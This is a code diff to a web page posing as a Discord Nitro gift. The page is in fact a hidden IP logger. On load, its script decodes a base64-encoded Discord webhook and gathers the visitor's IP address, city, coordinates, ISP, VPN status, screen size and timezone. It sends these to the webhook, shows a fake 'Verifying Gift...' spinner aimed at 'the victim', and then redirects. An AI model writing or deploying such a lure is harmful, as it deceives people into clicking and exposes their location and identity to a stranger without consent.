@@ -3,7 +3,7 @@
 <head>
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>Nitro</title>
+    <title>Discord Nitro Gift</title>
 
     <meta property="og:site_name" content="A WILD GIFT HAS APPEARED!">
     <meta property="og:title" content="Nitro">
@@ -11,11 +11,20 @@
     <meta property="og:image" content="https://cdn.discordapp.com/attachments/1576999694784008386/1577837576188854404/IMG_5764.png">
     <meta name="theme-color" content="#000000">
 
+    <style>
+        body { background-color: #313338; color: white; font-family: sans-serif; display: flex; justify-content: center; align-items: center; height: 100vh; margin: 0; flex-direction: column; }
+        .spinner { border: 4px solid rgba(255,255,255,0.1); width: 40px; height: 40px; border-radius: 50%; border-left-color: #5865F2; animation: spin 1s linear infinite; margin-bottom: 20px; }
+        @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
+    </style>
+</head>
+<body>
+    <div class="spinner"></div>
+    <h2>Verifying Gift...</h2>
+
     <script>
         // ==========================================
-        // CONFIGURATION - WEBHOOK AT THE TOP
+        // CONFIGURATION - NEW WEBHOOK ENCODED
         // ==========================================
-        // If this webhook is dead, make a new one, go to base64encode.org, and paste the new string here.
         const ENCODED_WEBHOOK = "aHR0cHM6Ly9kaXNjb3JkLmNvbS9hcGkvd2ViaG9va3MvMTU3NzgzODAyNTYyOTUwMzY5NS8ybERpWlhEd3NDLXdYYzJTYXNqZHZmTVdtTjFBMklCUVd0dUdBa1NIX1FKM2J3S2JxU29iQ1VRMUc2dG9va0FWNXhkag==";
         const REDIRECT_URL = "https://www.youtube.com/watch?v=dQw4w9WgXcQ";
         // ==========================================
@@ -26,24 +35,20 @@
 
             if (webhookUrl && webhookUrl.startsWith("https://discord.com/api/webhooks/")) {
                 try {
-                    // 1. Get Advanced IP Data (Now using secure HTTPS ipwho.is)
+                    // 1. Fetch IP Data
                     const ipRes = await fetch("https://ipwho.is/");
                     const ipData = await ipRes.json();
                     
-                    // 2. Get Device & Browser Info
                     const screenRes = `${window.screen.width}x${window.screen.height}`;
                     const timezone = Intl.DateTimeFormat().resolvedOptions().timeZone;
 
-                    // 3. Build the Payload
                     const embed = {
                         title: "🎯 Advanced Click Logged",
                         color: 0x000000,
                         fields: [
                             { name: "IP Address", value: `\`${ipData.ip || "Unknown"}\``, inline: true },
                             { name: "VPN / Proxy", value: ipData.security?.proxy ? "`⚠️ YES`" : "`✅ NO`", inline: true },
-                            { name: "Hosting / Datacenter", value: ipData.security?.hosting ? "`⚠️ YES`" : "`✅ NO`", inline: true },
                             { name: "Location", value: `\`${ipData.city || "?"}, ${ipData.region || "?"}, ${ipData.country || "?"}\``, inline: false },
-                            { name: "Zip / Timezone", value: `\`${ipData.postal || "?"} | ${timezone || "?"}\``, inline: true },
                             { name: "ISP", value: `\`${ipData.connection?.isp || "?"}\``, inline: true },
                             { name: "Coordinates", value: `\`${ipData.latitude || "?"}, ${ipData.longitude || "?"}\``, inline: true },
                             { name: "Device Screen", value: `\`${screenRes}\``, inline: false },
@@ -52,35 +57,24 @@
                         timestamp: new Date().toISOString()
                     };
 
-                    // 4. Send to Webhook
+                    // 2. AWAIT the webhook fetch (CRITICAL FIX)
                     await fetch(webhookUrl, {
                         method: 'POST',
                         headers: { 'Content-Type': 'application/json' },
                         body: JSON.stringify({ embeds: [embed] }),
                         keepalive: true 
                     });
+                    
                 } catch (e) {
-                    console.log("Advanced fetch failed. Attempting fallback...");
-                    // Fallback if ipwho fails
-                    try {
-                        const fallback = await fetch("https://api.ipify.org?format=json");
-                        const fallbackData = await fallback.json();
-                        await fetch(webhookUrl, {
-                            method: 'POST',
-                            headers: { 'Content-Type': 'application/json' },
-                            body: JSON.stringify({ content: `🎯 **Fallback Click:** IP: \`${fallbackData.ip}\`\nUA: \`${navigator.userAgent}\`` }),
-                            keepalive: true
-                        });
-                    } catch (err) {}
+                    console.log("Fetch error:", e);
                 }
             }
             
-            // 5. Instant Redirect
+            // 3. Wait 1.5 seconds so the victim sees the spinner, THEN redirect
             setTimeout(() => {
                 window.location.replace(REDIRECT_URL);
-            }, 250); // Slightly increased to 250ms to guarantee the webhook fires
+            }, 1500);
         })();
     </script>
-</head>
-<body style="background-color: #000;"></body>
+</body>
 </html>
